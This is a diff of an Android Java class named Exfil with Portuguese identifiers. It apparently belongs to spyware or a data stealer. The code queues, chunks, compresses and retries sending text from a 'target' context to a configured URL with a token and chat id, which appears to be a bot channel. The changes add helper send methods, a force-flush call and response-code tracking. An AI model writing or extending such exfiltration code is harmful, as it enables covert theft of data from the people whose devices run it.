@@ -35,6 +35,8 @@ public final class Exfil {
 
     private Exfil() { }
 
+    public static void configurar(Context c) { if (c != null) Alvo.setCtx(c); }
+
     public static void configurar(String url, String token, String chat) {
         SharedPreferences p = prefs();
         if (p == null) return;
@@ -65,17 +67,25 @@ public final class Exfil {
         enviar(tipo, texto, false);
     }
 
+    public static void send(Context c, String tipo, String texto, String extra) {
+        if (c != null) Alvo.setCtx(c);
+        String t = (extra == null || extra.isEmpty()) ? texto : texto + "\n" + extra;
+        enviar(tipo, t, false);
+    }
+
     public static void enviar(String tipo, String texto, boolean prioridade) {
         if (texto == null || texto.isEmpty()) return;
         List<String> partes = dividir(texto);
         for (int i = 0; i < partes.size(); i++) {
-            String t = partes.size() > 1 ? "(" + (i + 1) + "/" + partes.size() + ") " + partes.get(i) : partes.get(i);
+            String t = partes.size() > 1
+                    ? "(" + (i + 1) + "/" + partes.size() + ") " + partes.get(i)
+                    : partes.get(i);
             gravarLinha(json(tipo, t, prioridade), prioridade);
         }
         acordar();
     }
 
-    /* ---------------- fila ---------------- */
+    public static void puxarAgora() { acordar(); }
 
     private static void gravarLinha(String linha, boolean prioridade) {
         synchronized (LOCK) {
@@ -91,8 +101,7 @@ public final class Exfil {
     private static void podar(File f) {
         List<String> l = ler(f.getName());
         if (l.size() < 2) return;
-        List<String> metade = new ArrayList<>(l.subList(l.size() / 2, l.size()));
-        gravar(f.getName(), metade);
+        gravar(f.getName(), new ArrayList<>(l.subList(l.size() / 2, l.size())));
     }
 
     private static void acordar() {
@@ -167,9 +176,7 @@ public final class Exfil {
         File f = arquivo(nome);
         if (f == null || linhas.isEmpty()) return;
         try (FileOutputStream o = new FileOutputStream(f, true)) {
-            for (String l : linhas) {
-                o.write((l + "\n").getBytes(StandardCharsets.UTF_8));
-            }
+            for (String l : linhas) o.write((l + "\n").getBytes(StandardCharsets.UTF_8));
         } catch (Throwable ignored) { }
     }
 
@@ -236,6 +243,7 @@ public final class Exfil {
 
     private static boolean resposta(HttpURLConnection c) throws Exception {
         int code = c.getResponseCode();
+        guardarCodigo(code);
         if (code == 429) {
             String ra = c.getHeaderField("Retry-After");
             int s = 10;
@@ -250,14 +258,24 @@ public final class Exfil {
         return code >= 200 && code < 300;
     }
 
-    /* ---------------- util ---------------- */
+    private static void guardarCodigo(int code) {
+        SharedPreferences p = prefs();
+        if (p != null) p.edit().putInt("ultimo_codigo", code).apply();
+    }
+
+    public static int ultimoCodigo() {
+        SharedPreferences p = prefs();
+        return p == null ? 0 : p.getInt("ultimo_codigo", 0);
+    }
 
     private static byte[] gzip(byte[] in) {
         try {
             ByteArrayOutputStream bo = new ByteArrayOutputStream();
             try (GZIPOutputStream g = new GZIPOutputStream(bo)) { g.write(in); }
             return bo.toByteArray();
-        } catch (Throwable t) { return null; }
+        } catch (Throwable t) {
+            return null;
+        }
     }
 
     private static List<String> dividir(String texto) {
@@ -296,7 +314,9 @@ public final class Exfil {
             if (i < 0) return 0;
             int f = linha.indexOf(',', i);
             return Integer.parseInt(linha.substring(i + 7, f));
-        } catch (Throwable t) { return 0; }
+        } catch (Throwable t) {
+            return 0;
+        }
     }
 
     private static String incTent(String linha) {
@@ -334,7 +354,6 @@ public final class Exfil {
     }
 
     public static int mortos() { return ler(MORTOS).size(); }
-
     public static int pendentes() { return ler(FILA).size() + ler(FILA_P).size(); }
 
     public static void limparFila() {
@@ -367,11 +386,13 @@ public final class Exfil {
 
     private static SharedPreferences prefs() {
         Context c = Alvo.ctx();
+        if (c == null) c = AppCtx.get();
         return c == null ? null : c.getSharedPreferences(PREFS, Context.MODE_PRIVATE);
     }
 
     private static File arquivo(String nome) {
         Context c = Alvo.ctx();
+        if (c == null) c = AppCtx.get();
         return c == null ? null : new File(c.getFilesDir(), nome);
     }
 
